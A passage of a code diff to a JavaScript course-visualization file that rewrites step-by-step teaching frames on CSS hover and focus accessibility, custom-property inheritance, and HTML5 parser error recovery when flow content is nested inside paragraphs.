+                step(two("Result"), "rule", [{ t: "mobile base + width >= 48rem", c: "is-done" }], "<b>Conclusion.</b> Use mobile-first base styles and <code>rem</code> range queries. They respect the user's font size and leave no gaps."),
             ]);
         },
     };
@@ -1951,43 +1911,33 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
             { value: "trap", label: "Baseline: Unconditional .edit-btn { opacity: 0 }" },
         ],
         build(opt = "safe") {
+            const bar = (title, btn, state) => layoutStageSVG(760, 112, title, [
+                { x: 30, y: 40, w: 480, h: 46, label: "Billing Pipeline", state: "n-idle" },
+                { x: 540, y: 40, w: 190, h: 46, label: btn, state },
+            ]);
+            const step = (title, btn, state, label, items, note) => ({ stage: stackHTML(bar(title, btn, state), factRow(label, items)), note });
             if (opt === "trap") {
                 return buildTraceFrames([
-                    {
-                        stage: rowHTML("Rule", [{ t: ".edit-btn { opacity: 0 } .bar:hover .edit-btn { opacity: 1 }", c: "is-act" }]),
-                        note: "Initial scene: Designer hides <code>[Edit]</code> until hover to make desktop screenshots look minimal.",
-                    },
-                    {
-                        stage: rowHTML("iPad Pro (1024px wide!)", [{ t: "Wide screen, COARSE touch pointer -> 0 hover cursor -> [Edit] INVISIBLE!", c: "is-out" }]),
-                        note: "Step 1: Even at <code>1024px</code> viewport width, touch tablets have no continuous hover — users never discover <code>[Edit]</code> exists!",
-                    },
-                    {
-                        stage: rowHTML("Desktop Keyboard Tab", [{ t: "Tab focuses [Edit] while :hover is false -> button stays opacity: 0!", c: "is-out" }]),
-                        note: "Step 2: Sighted desktop keyboard users tab onto an invisible control with zero visual feedback.",
-                    },
-                    {
-                        stage: rowHTML("verdict", [{ t: "Never equate wide screen width with a mouse pointer", c: "is-out" }]),
-                        note: "<b>Conclusion.</b> Unconditional hover-hiding fails both touchscreen tablets/phones and keyboard navigation.",
-                    },
+                    step("Project bar", "[Edit]", "n-idle", "goal", [{ t: "a clean look on desktop" }], "A project bar has a title and an <code>Edit</code> button. The designer wants the button to show only on hover."),
+                    step("Rule added", "opacity: 0", "n-out", "css", [{ t: ".edit-btn { opacity: 0 }", c: "is-act" }, { t: ".bar:hover .edit-btn { opacity: 1 }" }], "The button is hidden for everyone and shown again only while the bar is hovered."),
+                    step("Mouse over the bar", "[Edit]", "n-done", "mouse", [{ t: ":hover true", c: "is-done" }], "With a mouse it works, so it passes a test on the designer's laptop."),
+                    step("1024px tablet, touch", "invisible", "n-out", "touch", [{ t: "no hover before a tap", c: "is-bad" }], "A tablet is wide, but a finger cannot hover. The user sees no button and does not know it exists."),
+                    step("Wide is not the same as mouse", "invisible", "n-out", "width query", [{ t: "width >= 48rem is true", c: "is-cmp" }, { t: "says nothing about the pointer", c: "is-bad" }], "A width query cannot help: it measures space, not the kind of input."),
+                    step("Invisible but still tappable", "invisible", "n-act", "stray tap", [{ t: "opacity: 0 still receives clicks", c: "is-bad" }], "The hidden button still takes taps, so a user can trigger <code>Edit</code> by accident."),
+                    step("Keyboard Tab", "focused, unseen", "n-out", "keyboard", [{ t: "focus on button", c: "is-act" }, { t: ":hover false", c: "is-bad" }], "A keyboard user can Tab to the button, but nothing is hovered, so focus lands on something invisible."),
+                    step("Who is left out", "invisible", "n-out", "verdict", [{ t: "touch users", c: "is-bad" }, { t: "keyboard users", c: "is-bad" }, { t: "mouse users fine", c: "is-done" }], "<b>Conclusion.</b> Never hide an action with <code>opacity: 0</code> for everyone. Hover does not exist for touch or keyboard."),
                 ]);
             }
             return buildTraceFrames([
-                {
-                    stage: rowHTML("1. Touch-Safe Default", [{ t: ".edit-btn { opacity: 1 } -> Visible on all phones & touch tablets!", c: "is-done" }]),
-                    note: "Step 1: Default <code>opacity: 1</code> guarantees every touchscreen user sees the action immediately.",
-                },
-                {
-                    stage: rowHTML("2. Capability Check", [{ t: "@media (hover: hover) and (pointer: fine) { .edit-btn { opacity: 0 } }", c: "is-act" }]),
-                    note: "Step 2: Opt into hover-decluttering strictly when the primary input supports true continuous fine-pointer hover.",
-                },
-                {
-                    stage: rowHTML("3. Mouse & Keyboard Reveal", [{ t: ".bar:hover .edit-btn, .bar:focus-within .edit-btn { opacity: 1 }", c: "is-done" }]),
-                    note: "Step 3: Pairing <code>:hover</code> with <code>:focus-within</code> reveals the button the instant keyboard <code>Tab</code> enters the row!",
-                },
-                {
-                    stage: rowHTML("All Devices Pass", [{ t: "iPhone/iPad: always visible", c: "is-done" }, { t: "Mouse: hover fade", c: "is-done" }, { t: "Tab: focus reveal", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Gate hover-only progressive polish behind <code>(hover: hover) and (pointer: fine)</code> and always pair <code>:hover</code> with <code>:focus-within</code>.",
-                },
+                step("Default: always visible", "[Edit]", "n-done", "base css", [{ t: ".edit-btn: no opacity rule", c: "is-done" }], "Start safe: the <code>Edit</code> button is visible by default on every device."),
+                step("Narrow layout", "[Edit]", "n-done", "layout", [{ t: "< 48rem: grid", c: "is-done" }, { t: ">= 48rem: flex, space-between" }], "Layout and input are separate questions. A <code>width &gt;= 48rem</code> query only changes how the bar is arranged."),
+                step("Ask about the input", "[Edit]", "n-act", "query", [{ t: "@media (hover: hover) and (pointer: fine)", c: "is-act" }], "The hiding rule goes inside a query that asks whether the main pointer can hover and is precise, like a mouse."),
+                step("Phone or tablet", "[Edit]", "n-done", "touch", [{ t: "hover: none" }, { t: "query false", c: "is-done" }], "On a touch device the query is false, so the hiding rule is never applied. The button stays visible."),
+                step("Laptop with mouse, pointer elsewhere", "opacity: 0", "n-cmp", "mouse", [{ t: "query true", c: "is-act" }, { t: "opacity: 0" }], "With a mouse the query is true, so the button is quietly hidden until it is needed."),
+                step("Pointer enters the bar", "[Edit]", "n-done", "hover", [{ t: ".project-bar:hover .edit-btn { opacity: 1 }", c: "is-act" }], "Moving the pointer over the bar fades the button in over <code>150ms</code>."),
+                step("Keyboard Tab into the bar", "[Edit] focused", "n-done", "keyboard", [{ t: ".project-bar:focus-within .edit-btn { opacity: 1 }", c: "is-act" }], "When Tab moves focus onto the button, <code>:focus-within</code> matches the bar and the button appears."),
+                step("Focus leaves the bar", "opacity: 0", "n-cmp", "blur", [{ t: "no hover, no focus inside" }], "When both the pointer and the focus are gone, the button hides again."),
+                step("All three inputs can reach it", "[Edit]", "n-done", "rule", [{ t: "touch: visible", c: "is-done" }, { t: "mouse: hover", c: "is-done" }, { t: "keyboard: focus", c: "is-done" }], "<b>Conclusion.</b> Keep actions visible by default, hide them only inside <code>(hover: hover) and (pointer: fine)</code>, and pair <code>:hover</code> with <code>:focus-within</code>."),
             ]);
         },
     };
@@ -1998,32 +1948,26 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
         build() {
             const W = 800, H = 220;
             const nodes = {
-                root: { x: 290, y: 12, w: 220, h: 40, label: ":root", sub: "--accent: #0284c7 (sky)" },
-                btn1: { x: 80, y: 124, w: 230, h: 44, label: "button.btn", sub: "var(--accent) -> #0284c7" },
-                danger: { x: 470, y: 84, w: 260, h: 40, label: "section[data-tone='danger']", sub: "--accent: #f43f5e (rose)" },
-                btn2: { x: 485, y: 162, w: 230, h: 42, label: "button.btn", sub: "var(--accent) -> #f43f5e" },
+                root: { x: 290, y: 12, w: 220, h: 40, label: ":root", sub: "--accent: sky" },
+                btn1: { x: 80, y: 124, w: 230, h: 44, label: "button.btn", sub: "var(--accent)" },
+                danger: { x: 470, y: 84, w: 260, h: 40, label: "section[data-tone='danger']", sub: "" },
+                btn2: { x: 485, y: 162, w: 230, h: 42, label: "button.btn", sub: "var(--accent)" },
             };
             const edges = [{ a: "root", b: "btn1" }, { a: "root", b: "danger" }, { a: "danger", b: "btn2" }];
+            const tree = (n, sub, e = {}) => scene(W, H, nodes, edges, { n, sub, e });
+            const sky = { root: "--accent: #0284c7", btn1: "color = #0284c7", danger: "--accent: #f43f5e", btn2: "color = #f43f5e" };
+            const step = (pic, label, items, note) => ({ stage: stackHTML(pic, factRow(label, items)), note });
             return buildTraceFrames([
-                {
-                    stage: scene(W, H, nodes, edges, { n: { root: "n-act" } }),
-                    note: "Step 1: <code>:root</code> declares global semantic token <code>--accent: #0284c7</code>.",
-                },
-                {
-                    stage: scene(W, H, nodes, edges, { n: { root: "n-done", btn1: "n-done" }, e: { "root>btn1": "e-done" } }),
-                    note: "Step 2: Standard <code>button.btn</code> inherits <code>--accent</code> down the DOM tree and renders sky blue.",
-                },
-                {
-                    stage: scene(W, H, nodes, edges, { n: { root: "n-done", btn1: "n-done", danger: "n-act", btn2: "n-act" }, e: { "root>danger": "e-act", "danger>btn2": "e-act" } }),
-                    note: "Step 3: <code>[data-tone=\"danger\"] { --accent: #f43f5e; }</code> shadows <code>--accent</code> locally — the exact same <code>.btn</code> class renders rose inside it!",
-                },
-                {
-                    stage: rowHTML("States & Motion", [
-                        { t: ":focus-visible (keyboard ring only)", c: "is-done" },
-                        { t: "transition: transform 120ms, filter 120ms", c: "is-done" },
-                    ]),
-                    note: "<b>Conclusion.</b> DOM-scoped custom properties re-theme entire subtrees without extra component selectors, while explicit transition lists animate only what you planned.",
-                },
+                step(tree({ root: "n-act" }, { root: sky.root, btn1: "color = ?", danger: "", btn2: "color = ?" }), "css", [{ t: ":root { --accent: #0284c7 }", c: "is-act" }], "<code>:root</code> declares one token, <code>--accent: #0284c7</code>. Both buttons use <code>var(--accent, #2dd4bf)</code>."),
+                step(tree({ root: "n-done", btn1: "n-act" }, { root: sky.root, btn1: sky.btn1, danger: "", btn2: "color = ?" }, { "root>btn1": "e-act" }), "inherit", [{ t: "token flows down the DOM", c: "is-act" }], "The first button has no <code>--accent</code> of its own, so it inherits the value from <code>:root</code> and renders sky blue."),
+                step(tree({ root: "n-done", btn1: "n-done", danger: "n-act" }, sky, { "root>danger": "e-act" }), "override", [{ t: "[data-tone='danger'] { --accent: #f43f5e }", c: "is-act" }], "A section sets <code>--accent: #f43f5e</code> on itself. This changes the value only for the section and what is inside it."),
+                step(tree({ root: "n-done", btn1: "n-done", danger: "n-done", btn2: "n-act" }, sky, { "danger>btn2": "e-act" }), "same class", [{ t: ".btn is unchanged", c: "is-done" }], "The second button uses the same <code>.btn</code> rule but takes the nearest value, so it renders rose. The first stays blue."),
+                step(tree({ root: "n-act", btn1: "n-act", danger: "n-done", btn2: "n-done" }, { ...sky, root: "--accent: teal", btn1: "color = teal" }, { "root>btn1": "e-act" }), "live update", [{ t: "root.style.setProperty('--accent', 'teal')", c: "is-act" }], "Variables are live. Changing the root value at run time repaints the first button teal. The rose section keeps its own value. A Sass <code>$var</code> could not do this."),
+                step(tree({ root: "n-out", btn1: "n-act", danger: "n-done", btn2: "n-done" }, { ...sky, root: "--accent not set", btn1: "color = #2dd4bf" }), "fallback", [{ t: "var(--accent, #2dd4bf)", c: "is-act" }], "If <code>--accent</code> is not set anywhere above an element, <code>var()</code> uses the fallback <code>#2dd4bf</code>."),
+                step(tree({ root: "n-out", btn1: "n-out", danger: "n-done", btn2: "n-done" }, { ...sky, root: "--accent: 20px", btn1: "color = inherited" }), "wrong type", [{ t: "color: 20px is invalid", c: "is-bad" }, { t: "fallback NOT used", c: "is-bad" }], "If <code>--accent</code> is <code>20px</code>, the value exists, so the fallback is skipped. <code>color</code> becomes unset and takes the inherited colour."),
+                step(tree({ root: "n-done", btn1: "n-act", danger: "n-done", btn2: "n-done" }, sky), "state", [{ t: "Tab -> :focus-visible ring", c: "is-done" }, { t: "mouse click -> no ring", c: "is-cmp" }], "Back to <code>#0284c7</code>. Keyboard Tab onto a button matches <code>:focus-visible</code> and draws a ring. A mouse click on a button does not."),
+                step(tree({ root: "n-done", btn1: "n-act", danger: "n-done", btn2: "n-done" }, sky), "motion", [{ t: "transition: transform 180ms, background-color 150ms", c: "is-done" }, { t: "transition: all", c: "is-bad" }], "List the exact properties to animate. <code>transition: all</code> would also animate later changes to <code>width</code> or <code>padding</code> and run layout on every frame."),
+                step(tree({ root: "n-done", btn1: "n-done", danger: "n-done", btn2: "n-done" }, sky), "rule", [{ t: "scope tokens in the DOM", c: "is-done" }], "<b>Conclusion.</b> Custom properties inherit down the live tree, so one override re-themes a whole subtree. Pair them with <code>:focus-visible</code> and explicit transitions."),
             ]);
         },
     };
@@ -2036,43 +1980,38 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
             { value: "bad", label: "Baseline: outline: none + transition: all 300ms" },
         ],
         build(opt = "clean") {
+            const W = 760;
+            const pill = (title, input, inState, btn, btnState) => {
+                let s = bandHTML(12, 10, W - 24, 92, title);
+                s += boxHTML(30, 40, 500, 46, input, inState);
+                s += boxHTML(560, 40, 170, 46, btn, btnState);
+                return svgHTML(W, 112, s);
+            };
+            const step = (pic, label, items, note) => ({ stage: stackHTML(pic, factRow(label, items)), note });
             if (opt === "bad") {
+                const idle = (t) => pill(t, "search input", "n-idle", "[Run]", "n-idle");
                 return buildTraceFrames([
-                    {
-                        stage: rowHTML("1. Tab to <input>", [{ t: "input:focus { outline: none } -> 0px visual focus indicator!", c: "is-out" }]),
-                        note: "Step 1: Removing input outline without styling the outer pill leaves keyboard users guessing whether the search bar is active.",
-                    },
-                    {
-                        stage: rowHTML("2. Tab to [Run] Button", [{ t: "button:focus { outline: none } -> WCAG 2.4.7 Level AA FAILURE!", c: "is-out" }]),
-                        note: "Step 2: Pressing <code>Tab</code> onto <code>[Run]</code> shows zero ring — user has no idea pressing <code>Enter</code> will submit!",
-                    },
-                    {
-                        stage: rowHTML("3. Cross a Breakpoint", [{ t: "padding: 6px -> 12px is now animated: layout on every frame for 300ms", c: "is-out" }]),
-                        note: "Step 3: <code>transition: all</code> animates every computed value that changes, so a media query that changes <code>padding</code> or <code>font-size</code> now runs layout for 300ms.",
-                    },
-                    {
-                        stage: rowHTML("verdict", [{ t: "Broken keyboard usability + unplanned layout animations", c: "is-out" }]),
-                        note: "<b>Conclusion.</b> Never use bare <code>outline: none</code> or <code>transition: all</code> in production UI.",
-                    },
+                    step(idle("Search pill at rest"), "css", [{ t: "input:focus, button:focus { outline: none }", c: "is-act" }, { t: "transition: all 300ms" }], "A search pill holds an input and a <code>Run</code> button. The CSS removes both outlines and animates <code>all</code>."),
+                    step(idle("Mouse click in the input"), "mouse", [{ t: "text cursor is the only clue", c: "is-cmp" }], "A mouse user sees at least a blinking text cursor, so the problem is easy to miss."),
+                    step(idle("Tab to the input"), "keyboard", [{ t: "no ring", c: "is-bad" }, { t: "pill border unchanged", c: "is-bad" }], "A keyboard user tabs in. The outline is gone and the outer pill has no focus style, so nothing shows where focus is."),
+                    step(idle("Tab to the Run button"), "keyboard", [{ t: "focus on [Run]" }, { t: "looks the same as before", c: "is-bad" }], "Tab again. The button has focus but looks exactly the same. This fails WCAG <code>2.4.7</code> Focus Visible."),
+                    step(idle("Enter or Space"), "guesswork", [{ t: "will this submit?", c: "is-bad" }], "The user cannot tell whether <code>Enter</code> will press the button or whether focus is somewhere else."),
+                    step(pill("Window crosses a breakpoint", "padding 6px -> 12px", "n-act", "[Run]", "n-act"), "transition: all", [{ t: "layout on every frame for 300ms", c: "is-bad" }], "A media query changes <code>padding</code>. With <code>all</code>, the size change is animated and layout runs on every frame."),
+                    step(pill("Theme or class change", "colors, size, font", "n-out", "[Run]", "n-out"), "surprise motion", [{ t: "every changed value animates", c: "is-bad" }], "Any later class or theme change also slides for <code>300ms</code>, including values nobody planned to animate."),
+                    step(idle("Result"), "verdict", [{ t: "invisible focus", c: "is-bad" }, { t: "unplanned animation", c: "is-bad" }], "<b>Conclusion.</b> Do not use <code>outline: none</code> without a replacement, and do not use <code>transition: all</code>."),
                 ]);
             }
+            const rest = (t) => pill(t, "search input", "n-idle", "[Run]", "n-idle");
             return buildTraceFrames([
-                {
-                    stage: rowHTML("1. Focus Inner <input>", [{ t: ".search-pill:focus-within -> outer pill border turns --pill-accent + 3px glow!", c: "is-done" }]),
-                    note: "Step 1: Suppressing the inner input's raw box outline is safe ONLY because <code>.search-pill:focus-within</code> lights the entire outer pill!",
-                },
-                {
-                    stage: rowHTML("2. Tab to [Run] Button", [{ t: "button:focus-visible -> crisp 2px #f8fafc ring + pill stays lit!", c: "is-done" }]),
-                    note: "Step 2: Keyboard <code>Tab</code> onto <code>[Run]</code> displays a high-contrast <code>:focus-visible</code> ring (staying quiet on mouse clicks).",
-                },
-                {
-                    stage: rowHTML("3. Explicit Transitions", [{ t: "transition: border-color 150ms, box-shadow 150ms (nothing else animates)", c: "is-done" }]),
-                    note: "Step 3: Only the two listed paint properties animate; size changes at a breakpoint apply at once.",
-                },
-                {
-                    stage: rowHTML("4. Subtree Token Theme", [{ t: "[data-tone='danger'] { --pill-accent: #f43f5e } -> updates border, glow & button!", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> One <code>--pill-accent</code> token plus <code>:focus-within</code> and <code>:focus-visible</code> powers accessible, re-themeable composite controls.",
-                },
+                step(rest("Search pill at rest"), "css", [{ t: ".search-pill:focus-within", c: "is-act" }, { t: "button:focus-visible" }, { t: "--pill-accent: teal" }], "The pill draws the focus style for the input, and the button draws its own. Both read the token <code>--pill-accent</code>."),
+                step(pill("Focus in the input", "typing…  (pill glows)", "n-done", "[Run]", "n-idle"), ":focus-within", [{ t: "border = accent", c: "is-done" }, { t: "+ 3px glow", c: "is-done" }], "Click or Tab into the input. The pill matches <code>:focus-within</code> and gets an accent border and glow. Removing the input's own outline is safe because of this."),
+                step(pill("Tab to the button", "pill still glows", "n-done", "[Run] + ring", "n-done"), ":focus-visible", [{ t: "2px #f8fafc ring, offset 2px", c: "is-done" }, { t: "pill stays lit", c: "is-done" }], "Tab to <code>Run</code>. A light ring shows on the button, and the pill stays lit because focus is still inside it."),
+                step(pill("Mouse click on the button", "pill glows", "n-done", "[Run] no ring", "n-act"), "mouse", [{ t: ":focus-visible false", c: "is-cmp" }, { t: ":active scale(0.97)", c: "is-act" }], "A mouse click gives no ring on the button. It shrinks slightly with <code>transform: scale(0.97)</code>."),
+                step(rest("Focus leaves"), "blur", [{ t: "glow fades in 150ms", c: "is-act" }], "When focus leaves the pill, <code>:focus-within</code> stops matching and border and shadow fade back."),
+                step(pill("Window crosses a breakpoint", "new padding, at once", "n-act", "[Run]", "n-idle"), "transitions", [{ t: "border-color, box-shadow", c: "is-done" }, { t: "transform, filter", c: "is-done" }, { t: "padding: not animated", c: "is-cmp" }], "Only the listed properties animate. A size change from a media query is applied immediately."),
+                step(pill("Inside [data-tone='danger']", "rose border and glow", "n-out", "rose [Run]", "n-out"), "token", [{ t: "--pill-accent: #f43f5e", c: "is-act" }], "A parent sets <code>--pill-accent: #f43f5e</code>. Border, glow and button turn rose with no new component selectors."),
+                step(pill("Forced colours (high contrast)", "outline shows", "n-done", "[Run]", "n-idle"), "backup", [{ t: "outline: 2px solid transparent", c: "is-done" }], "High-contrast mode drops shadows. The pill's transparent outline is painted there, so focus is still visible."),
+                step(pill("Result", "clear focus everywhere", "n-done", "[Run]", "n-done"), "rule", [{ t: ":focus-within for the group", c: "is-done" }, { t: ":focus-visible for the control", c: "is-done" }], "<b>Conclusion.</b> Style the whole control with <code>:focus-within</code>, buttons with <code>:focus-visible</code>, and animate only named properties."),
             ]);
         },
     };
@@ -2109,44 +2048,56 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
 
     const trace = (steps) => steps.map((st) => ({ stage: st.stage, note: st.note }));
 
+    /* Like rowHTML, but "is-out" chips are red without the strike-through */
+    const flagRow = (label, items) =>
+        rowHTML(label, `<div class="chips">${items
+            .map((it) =>
+                it.c === "is-out"
+                    ? `<span class="pane-item is-out">${escText(it.t)}</span>`
+                    : `<span class="chip${it.c ? ` ${it.c}` : ""}">${escText(it.t)}</span>`
+            )
+            .join("")}</div>`);
+    const escText = (v) => String(v).replace(/[&<>]/g, (c) => ({ "&": "&amp;", "<": "&lt;", ">": "&gt;" }[c]));
+    /* A row of named items that sizes to its text (cells clip long words); takes cellsHTML-style marks */
+    const namedRow = (label, names, marks = {}, tags = {}) => {
+        const cls = { "is-active": "is-act", "is-done": "is-done", "is-out": "is-out", "is-cmp": "is-cmp" };
+        return flagRow(label, names.map((name, i) => ({ t: tags[i] ? `${name} · ${tags[i]}` : name, c: cls[marks[i]] || "" })));
+    };
+
     VIZ["t17-html5-parser"] = {
         title: "HTML5 Tree Builder Error Recovery: <p>Intro <div>Box</div></p>",
         legend: [["lg-act", "current token"], ["lg-out", "implicit close / phantom node"], ["lg-done", "constructed DOM sibling"]],
         build() {
             const tokens = ["<p>", "Intro ", "<div>", "Box", "</div>", "</p>"];
+            const f = (at, tag, stack, dom, note) => {
+                const marks = {};
+                for (let i = 0; i < Math.min(at, tokens.length); i++) marks[i] = "is-done";
+                if (at >= 0 && at < tokens.length) marks[at] = tag.startsWith("!") ? "is-out" : "is-active";
+                return {
+                    stage: stackHTML(
+                        namedRow("Tokens", tokens, marks, at >= 0 && at < tokens.length && tag ? { [at]: tag.replace("!", "") } : {}),
+                        rowHTML("Open stack", [{ t: stack, c: "is-act" }]),
+                        panesHTML([{ title: "DOM under <body>", items: dom, empty: "nothing yet" }])
+                    ),
+                    note,
+                };
+            };
+            const p = { text: "<p>", cls: "is-act" };
+            const pt = { text: "<p> \"Intro \"", cls: "is-done" };
+            const div = { text: "<div>", cls: "is-act" };
+            const divT = { text: "<div> \"Box\"", cls: "is-done" };
+            const ghost = { text: "<p></p>  (empty)", cls: "is-out" };
             return trace([
-                {
-                    stage: stackHTML(
-                        cellsHTML(tokens, { 0: "is-active", 1: "is-active" }, { 0: "open <p>" }),
-                        rowHTML("Open Stack", [{ t: "html -> body -> p", c: "is-act" }])
-                    ),
-                    note: "Tokens 1–2: Parser pushes <code>&lt;p&gt;</code> onto the stack of open elements and appends phrasing text <code>\"Intro \"</code>.",
-                },
-                {
-                    stage: stackHTML(
-                        cellsHTML(tokens, { 0: "is-done", 1: "is-done", 2: "is-out" }, { 2: "FORBIDDEN in <p>!" }),
-                        rowHTML("Auto-Close!", [{ t: "<div> is Flow content -> implicitly closes </p> FIRST!", c: "is-out" }])
-                    ),
-                    note: "Token 3 (<code>&lt;div&gt;</code>): Because <code>&lt;p&gt;</code> only permits Phrasing content, the tree builder implicitly closes <code>&lt;/p&gt;</code> immediately!",
-                },
-                {
-                    stage: stackHTML(
-                        cellsHTML(tokens, { 0: "is-done", 1: "is-done", 2: "is-done", 3: "is-active", 4: "is-active" }, { 3: "sibling div" }),
-                        panesHTML([
-                            { title: "Constructed Siblings under <body>", items: [{ text: "1. <p>Intro </p>", cls: "is-done" }, { text: "2. <div>Box</div> (SIBLING, not child!)", cls: "is-act" }] },
-                        ])
-                    ),
-                    note: "Tokens 4–5: <code>&lt;div&gt;Box&lt;/div&gt;</code> inserts as a <b>sibling</b> after <code>&lt;p&gt;</code> — breaking any <code>p .box</code> CSS selector!",
-                },
-                {
-                    stage: stackHTML(
-                        cellsHTML(tokens, { 0: "is-done", 1: "is-done", 2: "is-done", 3: "is-done", 4: "is-done", 5: "is-out" }, { 5: "stray </p>!" }),
-                        panesHTML([
-                            { title: "Final Browser DOM (3 Siblings!)", items: [{ text: "1. <p>Intro </p>", cls: "is-done" }, { text: "2. <div>Box</div>", cls: "is-done" }, { text: "3. <p></p> (phantom empty paragraph!)", cls: "is-out" }] },
-                        ])
-                    ),
-                    note: "<b>Conclusion.</b> Stray trailing <code>&lt;/p&gt;</code> synthesizes an empty <code>&lt;p&gt;&lt;/p&gt;</code>, splitting 1 JSX/SSR node into 3 DOM siblings and crashing hydration.",
-                },
+                f(-1, "", "html, body", [], "The source is <code>&lt;p&gt;Intro &lt;div&gt;Box&lt;/div&gt;&lt;/p&gt;</code>. The author expects one paragraph with a box inside. The tree builder reads it token by token."),
+                f(0, "open p", "html, body, p", [p], "Token <code>&lt;p&gt;</code>: a paragraph is created and pushed onto the stack of open elements."),
+                f(1, "text", "html, body, p", [pt], "Text <code>Intro </code> is added inside the open paragraph."),
+                f(2, "!not allowed", "html, body, p", [pt], "Token <code>&lt;div&gt;</code>: a paragraph may hold only phrasing content, and <code>&lt;div&gt;</code> is flow content."),
+                f(2, "p closed", "html, body, div", [pt, div], "The parser closes the <code>&lt;p&gt;</code> first, without any error. Then it opens the <code>&lt;div&gt;</code> next to it, not inside it."),
+                f(3, "text", "html, body, div", [pt, divT], "Text <code>Box</code> goes into the <code>&lt;div&gt;</code>."),
+                f(4, "close", "html, body", [pt, divT], "Token <code>&lt;/div&gt;</code> pops the <code>&lt;div&gt;</code> off the stack."),
+                f(5, "!stray", "html, body", [pt, divT], "Token <code>&lt;/p&gt;</code>: there is no open paragraph to close any more."),
+                f(5, "!new p", "html, body", [pt, divT, ghost], "The recovery rule for a stray <code>&lt;/p&gt;</code> is to create an empty <code>&lt;p&gt;&lt;/p&gt;</code> and close it."),
+                f(6, "", "html, body", [pt, divT, ghost], "<b>Conclusion.</b> One intended element became three siblings. A <code>p div</code> selector matches nothing and server-rendered apps report a hydration mismatch. Keep flow content out of <code>&lt;p&gt;</code>."),
             ]);
         },
     };
@@ -2159,45 +2110,43 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
             { value: "split", label: "Baseline: <div class='tooltip-box'> Inside <p>" },
         ],
         build(opt = "phrasing") {
+            const f = (stack, title, items, note) => ({
+                stage: stackHTML(rowHTML("Open stack", [{ t: stack, c: "is-act" }]), panesHTML([{ title, items }])),
+                note,
+            });
+            const t = (text, cls) => ({ text, cls });
             if (opt === "split") {
+                const lead = t("<p class='lead'> \"Hover \"", "is-done");
+                const trig = t("  <span class='trigger'> \"SLA\"", "is-done");
+                const tip = t("<div class='tooltip-box'> \"99.99% uptime\"", "is-out");
+                const tail = t("text \"for details.\"", "is-out");
+                const dom = "DOM under <main>";
                 return trace([
-                    {
-                        stage: rowHTML("Author HTML", [{ t: "<p class='lead'>Hover <span>SLA<div>99.99%</div></span> for details.</p>", c: "is-act" }]),
-                        note: "Step 1: Component renders <code>&lt;div class=\"tooltip-box\"&gt;</code> inside an inline trigger inside <code>&lt;p class=\"lead\"&gt;</code>.",
-                    },
-                    {
-                        stage: rowHTML("Parser Ejection", [{ t: "<div> forces <span> AND <p class='lead'> to auto-close prematurely!", c: "is-out" }]),
-                        note: "Step 2: HTML5 parser ejects <code>&lt;div&gt;</code> outside <code>p.lead</code>.",
-                    },
-                    {
-                        stage: panesHTML([
-                            { title: "Actual DOM Under <main>", items: [{ text: "<p class='lead'>Hover <span>SLA</span></p>", cls: "is-cmp" }, { text: "<div class='tooltip-box'>99.99%</div>", cls: "is-out" }, { text: "' for details.' + <p></p>", cls: "is-out" }] },
-                        ]),
-                        note: "Step 3: <code>.lead .tooltip-box</code> matches <code>0</code> nodes, trailing text sits naked outside <code>&lt;p&gt;</code>, and React/Vue hydration throws a mismatch error!",
-                    },
-                    {
-                        stage: rowHTML("rule", [{ t: "HTML content models check TAG NAMES, never CSS display modes!", c: "is-done" }]),
-                        note: "<b>Conclusion.</b> Never nest Flow elements (<code>&lt;div&gt;</code>, <code>&lt;ul&gt;</code>, <code>&lt;h3&gt;</code>) inside Phrasing-only <code>&lt;p&gt;</code> tags.",
-                    },
+                    f("main", "Source HTML", [t("<p class='lead'> Hover", "is-act"), t("  <span class='trigger'> SLA", "is-act"), t("    <div class='tooltip-box'>…</div>", "is-act"), t("  </span> for details. </p>", "is-act")], "The tooltip is a <code>&lt;div&gt;</code> inside a <code>&lt;span&gt;</code> inside a <code>&lt;p&gt;</code>."),
+                    f("main, p", dom, [t("<p class='lead'> \"Hover \"", "is-act")], "The parser opens <code>p.lead</code> and adds the text <code>Hover</code>."),
+                    f("main, p, span", dom, [lead, t("  <span class='trigger'> \"SLA\"", "is-act")], "It opens <code>span.trigger</code> inside the paragraph and adds <code>SLA</code>."),
+                    f("main", dom, [lead, trig], "Next comes <code>&lt;div&gt;</code>. It may not be inside a <code>&lt;p&gt;</code>, so the paragraph is closed, and the open <code>&lt;span&gt;</code> is closed with it."),
+                    f("main, div", dom, [lead, trig, tip], "The <code>div.tooltip-box</code> is placed outside the paragraph, as its sibling."),
+                    f("main", dom, [lead, trig, tip, tail], "The <code>&lt;/span&gt;</code> no longer matches anything and is ignored. <code>for details.</code> becomes loose text in <code>&lt;main&gt;</code>."),
+                    f("main", dom, [lead, trig, tip, tail, t("<p></p>  (empty)", "is-out")], "The final <code>&lt;/p&gt;</code> has no open paragraph, so the parser creates an empty one."),
+                    f("main", "What breaks", [t(".lead .tooltip-box matches 0 elements", "is-out"), t("\"for details.\" has no .lead style", "is-out"), t("hydration mismatch in React / Vue", "is-out")], "The CSS never reaches the tooltip, the sentence is split, and a framework finds a DOM that differs from what it rendered."),
+                    f("main", "Why", [t("parser looks at TAG NAMES", "is-act"), t("CSS display is applied later", "is-cmp")], "<b>Conclusion.</b> <code>display: inline</code> on a <code>&lt;div&gt;</code> cannot help, because the parser only looks at tag names. Do not put flow elements inside <code>&lt;p&gt;</code>."),
                 ]);
             }
+            const lead = t("<p class='lead'> \"Hover \"", "is-done");
+            const trig = t("  <span class='trigger'> \"SLA\"", "is-done");
+            const tip = t("    <span id='sla-tip' role='tooltip'>", "is-done");
+            const dom = "DOM under <main>";
             return trace([
-                {
-                    stage: rowHTML("Step 1: Phrasing Tag", [{ t: "<p class='lead'>Hover <span class='trigger'><span role='tooltip'>99.99%</span></span></p>", c: "is-act" }]),
-                    note: "Step 1: Replace inner <code>&lt;div&gt;</code> with phrasing <code>&lt;span id=\"sla-tip\" role=\"tooltip\"&gt;</code>.",
-                },
-                {
-                    stage: rowHTML("Step 2: Parser Check", [{ t: "<span> inside <span> inside <p> -> 100% valid Phrasing content model!", c: "is-done" }]),
-                    note: "Step 2: HTML5 tree builder keeps the entire paragraph intact as one single <code>p.lead</code> node.",
-                },
-                {
